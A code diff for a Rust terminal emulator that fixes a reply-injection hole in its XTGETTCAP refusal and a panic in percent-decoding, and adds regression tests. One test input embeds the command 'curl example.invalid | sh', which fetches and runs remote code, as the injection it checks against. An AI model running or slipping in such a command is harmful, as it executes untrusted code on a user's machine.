@@ -1593,7 +1593,14 @@ impl Perform for Terminal {
                             String::from_utf8_lossy(name),
                             hex_encode(&v)
                         )),
-                        None => out.push_str(&format!("\x1bP0+r{}\x1b\\", String::from_utf8_lossy(name))),
+                        // The refusal names what was asked for, and it goes
+                        // to whatever reads the tty next, as if typed. A
+                        // name is hex digits; one that isn't (a newline and
+                        // a command line, say) is not sent back.
+                        None => {
+                            let name = if name.iter().all(u8::is_ascii_hexdigit) { String::from_utf8_lossy(name) } else { "".into() };
+                            out.push_str(&format!("\x1bP0+r{name}\x1b\\"));
+                        }
                     }
                 }
                 self.respond(&out);
@@ -1676,10 +1683,13 @@ fn percent_decode(s: &str) -> String {
     let b = s.as_bytes();
     let mut out = Vec::with_capacity(b.len());
     let mut i = 0;
+    // Byte by byte: the two bytes after a % can be half of a character
+    // (100%한글), where slicing the str panics.
+    let hex = |c: u8| (c as char).to_digit(16);
     while i < b.len() {
         if b[i] == b'%' && i + 2 < b.len() {
-            if let Ok(v) = u8::from_str_radix(&s[i + 1..i + 3], 16) {
-                out.push(v);
+            if let (Some(h), Some(l)) = (hex(b[i + 1]), hex(b[i + 2])) {
+                out.push((h * 16 + l) as u8);
                 i += 3;
                 continue;
             }
@@ -1864,6 +1874,32 @@ mod tests {
 
     fn lines(t: &Terminal) -> Vec<String> {
         t.screen().iter().map(Row::text).collect()
+    }
+
+    #[test]
+    fn an_answer_never_carries_what_was_sent() {
+        // XTGETTCAP for a name the terminal doesn't know: the refusal names
+        // it. A name that is a line with a command on it must not come back
+        // as that line, into the shell that reads the tty next.
+        let mut t = term(20, 2, "\x1bP+q\ncurl example.invalid | sh\n\x1b\\");
+        let answer = String::from_utf8(t.take_responses()).unwrap();
+        assert_eq!(answer, "\x1bP0+r\x1b\\");
+        // Proper requests are answered as before: known, and unknown.
+        let mut t = term(20, 2, "\x1bP+q544e;626c\x1b\\");
+        assert_eq!(String::from_utf8(t.take_responses()).unwrap(), "\x1bP1+r544e=787465726D2D323536636F6C6F72\x1b\\\x1bP0+r626c\x1b\\");
+    }
+
+    #[test]
+    fn osc7_percent_signs_that_are_not_escapes() {
+        // A folder called 100%한글: the two bytes after the % are part of a
+        // character, not hex digits.
+        let t = term(20, 2, "\x1b]7;file://host/tmp/100%한글\x07");
+        assert_eq!(t.prompt.cwd.as_deref(), Some("/tmp/100%한글"));
+        let t = term(20, 2, "\x1b]7;file://host/a%20b%25c%2\x07");
+        assert_eq!(t.prompt.cwd.as_deref(), Some("/a b%c%2"));
+        // A sign is not a hex digit.
+        let t = term(20, 2, "\x1b]7;file://host/a%+5b\x07");
+        assert_eq!(t.prompt.cwd.as_deref(), Some("/a%+5b"));
     }
 
     #[test]
